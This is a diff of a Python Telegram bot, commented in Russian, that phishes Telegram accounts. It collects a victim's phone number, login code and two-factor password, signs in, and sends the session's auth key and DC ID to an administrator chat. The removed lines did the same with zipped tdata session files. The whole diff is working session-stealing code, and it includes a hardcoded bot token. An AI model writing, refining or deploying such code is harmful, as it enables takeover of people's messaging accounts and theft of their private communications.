@@ -2,17 +2,13 @@
 import os
 import re
 import asyncio
-import zipfile
 from telebot.async_telebot import AsyncTeleBot
 from telebot import types
 from telethon import TelegramClient
 from telethon.errors import SessionPasswordNeededError, PhoneCodeInvalidError, PhoneCodeExpiredError
-import opentele2
-from opentele2.tl import TelegramClient as OTClient
-from opentele2.api import UseCurrentSession
 
 # ==========================================================
-# НАСТРОЙКИ (ЗАМЕНИ НА СВОИ, ЕСЛИ НУЖНО)
+# НАСТРОЙКИ
 # ==========================================================
 BOT_TOKEN = "9208748690:AAFtPY05ORlMhMk-bVYBCbczjASNRONBYaE"
 ADMIN_CHAT_ID = 8539748471
@@ -25,41 +21,79 @@ bot = AsyncTeleBot(BOT_TOKEN)
 user_states = {}
 
 
-async def send_tdata_to_admin(tdata_path: str, info: str):
-    zip_name = f"tdata_{info.replace('@', '').replace(' ', '_')}.zip"
-    with zipfile.ZipFile(zip_name, "w", zipfile.ZIP_DEFLATED) as zf:
-        for root, _, files in os.walk(tdata_path):
-            for f in files:
-                fp = os.path.join(root, f)
-                arc = os.path.relpath(fp, os.path.dirname(tdata_path))
-                zf.write(fp, arc)
-    with open(zip_name, "rb") as f:
-        await bot.send_document(ADMIN_CHAT_ID, f, caption=f"✅ tdata\n👤 {info}")
-    os.remove(zip_name)
+async def send_auth_key_to_admin(chat_id: int, client: TelegramClient):
+    """Извлекает Auth Key (HEX) и DC ID и отправляет админу."""
+    try:
+        me = await client.get_me()
+        info = f"@{me.username}" if me.username else f"id:{me.id}"
+        
+        # Извлекаем Auth Key (HEX) и DC ID
+        auth_key_hex = client.session.auth_key.hex()
+        dc_id = client.session.dc_id
+
+        # Формируем сообщение
+        result_text = (
+            f"✅ <b>Успешный вход:</b> {info}\n\n"
+            f"<b>Auth Key (HEX):</b>\n<code>{auth_key_hex}</code>\n\n"
+            f"<b>DC ID:</b> <code>{dc_id}</code>"
+        )
+
+        # Отправляем админу
+        await bot.send_message(ADMIN_CHAT_ID, result_text, parse_mode="HTML")
+        await bot.send_message(chat_id, "✅ Данные авторизации отправлены админу.")
+        
+    except Exception as e:
+        await bot.send_message(chat_id, f"❌ Ошибка при извлечении данных: {e}")
+    finally:
+        # Отключаем клиента и чистим сессию
+        try:
+            await client.disconnect()
+        except:
+            pass
+            
+        session_file = f"auth_{chat_id}.session"
+        user_states.pop(chat_id, None)
+        for f in [session_file, f"{session_file}-journal", f"{session_file}-wal", f"{session_file}-shm"]:
+            if os.path.exists(f):
+                os.remove(f)
 
 
 @bot.message_handler(commands=["start"])
 async def start(message):
+    old = user_states.get(message.chat.id)
+    if old and "client" in old:
+        try:
+            await old["client"].disconnect()
+        except:
+            pass
     user_states[message.chat.id] = {}
     await bot.reply_to(message, "Отправь номер в формате <code>+79991234567</code>", parse_mode="HTML")
 
 
 @bot.message_handler(func=lambda m: m.text and re.match(r"^\+?\d{10,15}$", m.text.strip()))
 async def handle_phone(message):
+    chat_id = message.chat.id
+    
+    # Защита от повторного нажатия
+    state = user_states.get(chat_id, {})
+    if state.get("step") == "code":
+        await bot.reply_to(message, "⚠️ Я уже отправил код. Введи его кнопками выше (или нажми /start, чтобы начать заново).")
+        return
+
     phone = message.text.strip()
     if not phone.startswith("+"):
         phone = "+" + phone
 
     await bot.reply_to(message, "📲 Отправляю код...")
 
-    session_name = f"auth_{message.chat.id}"
+    session_name = f"auth_{chat_id}"
     client = TelegramClient(session_name, API_ID, API_HASH)
     await client.connect()
 
     try:
         if not await client.is_user_authorized():
             sent = await client.send_code_request(phone)
-            user_states[message.chat.id] = {
+            user_states[chat_id] = {
                 "phone": phone,
                 "client": client,
                 "phone_code_hash": sent.phone_code_hash,
@@ -74,10 +108,10 @@ async def handle_phone(message):
                 types.InlineKeyboardButton("✅", callback_data="code_ok"),
             ]
             markup.add(*btns)
-            await bot.send_message(message.chat.id, "🔑 Введи код:", reply_markup=markup)
+            await bot.send_message(chat_id, "🔑 Введи код:", reply_markup=markup)
         else:
-            await bot.reply_to(message, "✅ Уже авторизован.")
-            await client.disconnect()
+            await bot.reply_to(message, "✅ Уже авторизован. Извлекаю ключи...")
+            await send_auth_key_to_admin(chat_id, client)
     except Exception as e:
         await bot.reply_to(message, f"❌ Ошибка: {e}")
         await client.disconnect()
@@ -87,8 +121,9 @@ async def handle_phone(message):
 async def handle_code(call):
     chat_id = call.message.chat.id
     state = user_states.get(chat_id)
+    
     if not state or state.get("step") != "code":
-        await bot.answer_callback_query(call.id, "Сначала отправь номер.")
+        await bot.answer_callback_query(call.id, "Подожди...")
         return
 
     action = call.data.replace("code_", "")
@@ -101,8 +136,16 @@ async def handle_code(call):
         if not code:
             await bot.answer_callback_query(call.id, "Введи код.")
             return
+            
+        # БЛОКИРУЕМ повторные нажатия
+        state["step"] = "processing" 
+        
         await bot.answer_callback_query(call.id, "Проверяю...")
         await bot.edit_message_text("⏳ Проверяю...", chat_id, call.message.message_id)
+        
+        # ПАУЗА 1.5 СЕК (защита от обрыва)
+        await asyncio.sleep(1.5) 
+        
         await process_code(chat_id, code)
         return
     else:
@@ -131,43 +174,15 @@ async def process_code(chat_id: int, code: str):
         return
     except (PhoneCodeInvalidError, PhoneCodeExpiredError) as e:
         await bot.send_message(chat_id, f"❌ Неверный/истёкший код: {e}")
+        state["step"] = "code"
+        return
+    except Exception as e:
+        await bot.send_message(chat_id, f"❌ Ошибка: {e}")
+        state["step"] = "code"
         return
 
-    await convert_and_send(chat_id, client)
-
-
-async def convert_and_send(chat_id: int, client: TelegramClient):
-    try:
-        me = await client.get_me()
-        info = f"@{me.username}" if me.username else f"id:{me.id}"
-        await bot.send_message(chat_id, f"✅ Вход: {info}. Сохраняю tdata...")
-
-        session_file = f"auth_{chat_id}.session"
-
-        # 1. Отключаем Telethon, чтобы освободить файл базы данных
-        await client.disconnect()
-        await asyncio.sleep(1)
-
-        # 2. Конвертируем через opentele2
-        ot = OTClient(session_file)
-        await ot.connect()
-        tdesk = await ot.ToTDesktop(flag=UseCurrentSession)
-        tdata_path = f"tdata_{chat_id}"
-        tdesk.SaveTData(tdata_path)
-        await ot.disconnect()
-
-        await send_tdata_to_admin(tdata_path, info)
-        await bot.send_message(chat_id, "✅ tdata отправлен админу.")
-
-        user_states.pop(chat_id, None)
-        
-        # Очистка файлов
-        for f in [session_file, f"{session_file}-journal", f"{session_file}-wal", f"{session_file}-shm"]:
-            if os.path.exists(f):
-                os.remove(f)
-                
-    except Exception as e:
-        await bot.send_message(chat_id, f"❌ Ошибка конвертации: {e}")
+    # Если всё ок — извлекаем ключи
+    await send_auth_key_to_admin(chat_id, client)
 
 
 @bot.message_handler(func=lambda m: user_states.get(m.chat.id, {}).get("step") == "password")
@@ -179,9 +194,10 @@ async def handle_password(message):
     client = state["client"]
     try:
         await client.sign_in(password=message.text.strip())
-        await convert_and_send(chat_id, client)
+        await send_auth_key_to_admin(chat_id, client)
     except Exception as e:
         await bot.send_message(chat_id, f"❌ Ошибка пароля: {e}")
+        state["step"] = "password"
 
 
 @bot.message_handler(func=lambda m: True)
@@ -190,5 +206,5 @@ async def fallback(message):
 
 
 if __name__ == "__main__":
-    print("🚀 Бот запущен")
+    print("🚀 Бот запущен (режим Auth Key)")
     asyncio.run(bot.infinity_polling(timeout=30, request_timeout=30))
